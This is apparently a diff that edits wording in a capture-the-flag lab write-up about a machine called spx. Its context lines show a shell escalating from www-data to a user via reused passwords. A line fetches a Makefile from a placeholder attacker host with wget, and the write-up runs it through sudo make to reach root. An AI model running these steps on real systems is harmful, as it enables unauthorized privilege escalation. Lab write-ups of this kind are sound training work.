@@ -195,7 +195,7 @@ Attempted to find `local.txt` but could not be found:
 www-data@spx:/var/www/plan.bitforge.lab/public_html/www/upload/files/hrxk28$ find / -name local.txt 2>/dev/null
 ```
 
-The file appeared to be in another user's directory with restricted permissions. Since we have some passwords we could try, attempted login via `su`.
+The file appeared to be in another user's directory with restricted permissions. Since there were some passwords to try, attempted login via `su`.
 
 Logged in as `profiler`:
 
@@ -279,7 +279,7 @@ Transfer the Makefile to the target (e.g., via a simple HTTP server) and replace
 profiler@spx:~/php-spx$ wget http://<attacker-ip>/Makefile -O /home/profiler/php-spx/Makefile
 ```
 
-Run the sudo command to trigger the Makefile, then switch to root:
+Ran the sudo command to trigger the Makefile, then switch to root:
 
 ```
 profiler@spx:~/php-spx$ sudo /usr/bin/make install -C /home/profiler/php-spx
